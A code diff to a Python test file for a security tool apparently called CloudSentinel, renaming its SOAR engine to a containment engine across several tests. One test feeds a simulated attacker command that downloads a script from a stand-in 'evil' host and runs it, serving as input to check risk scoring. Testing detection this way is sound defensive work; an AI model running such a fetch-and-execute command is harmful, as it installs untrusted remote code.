@@ -1,4 +1,4 @@
-"""Final coverage batch: forwarder, graph, VFS agent, observability, metrics, SOAR, server."""
+"""Final coverage batch: forwarder, graph, VFS agent, observability, metrics, CONTAINMENT, server."""
 
 from __future__ import annotations
 
@@ -19,7 +19,7 @@ from cloudsentinel.server import (
     _split_unquoted,
     _strip_unquoted_redirects,
 )
-from cloudsentinel.soar import SOAREngine
+from cloudsentinel.containment import CONTAINMENTEngine
 from cloudsentinel.vfs_agent import VFSAgent, VFSContext
 
 
@@ -634,11 +634,11 @@ def test_metrics_properties() -> None:
 
 
 @pytest.mark.asyncio
-async def test_soar_more_branches() -> None:
-    soar = SOAREngine(risk_threshold=70, firewall_enabled=False, firewall_dry_run=True)
-    assert soar.is_allowlisted("10.1.1.1") is True
-    assert soar.is_allowlisted("8.8.8.8") is False
-    low = await soar.process_event(
+async def test_containment_more_branches() -> None:
+    containment = CONTAINMENTEngine(risk_threshold=70, firewall_enabled=False, firewall_dry_run=True)
+    assert containment.is_allowlisted("10.1.1.1") is True
+    assert containment.is_allowlisted("8.8.8.8") is False
+    low = await containment.process_event(
         "low",
         {
             "eventid": "cloudsentinel.session.connect",
@@ -646,8 +646,8 @@ async def test_soar_more_branches() -> None:
             "src_ip": "8.8.8.8",
         },
     )
-    assert low["cloudsentinel_soar_action"] in {"none", "detect_only"}
-    high = await soar.process_event(
+    assert low["cloudsentinel_containment_action"] in {"none", "detect_only"}
+    high = await containment.process_event(
         "high",
         {
             "eventid": "cloudsentinel.command.input",
@@ -656,7 +656,7 @@ async def test_soar_more_branches() -> None:
             "input": "wget http://evil/bot.sh && chmod 777 bot.sh && bash -c ./bot.sh",
         },
     )
-    assert high["cloudsentinel_soar_action"] in {"detect_only", "none"}
+    assert high["cloudsentinel_containment_action"] in {"detect_only", "none"}
 
 
 @pytest.mark.asyncio
@@ -676,7 +676,7 @@ async def test_server_extra_branches() -> None:
     server = CloudSentinelSSHServer(
         settings=settings,
         pipeline=types.SimpleNamespace(),
-        soar=types.SimpleNamespace(),
+        containment=types.SimpleNamespace(),
         hassh_dna=types.SimpleNamespace(),
         limiter=ConnectionLimiter(max_total=0),
     )
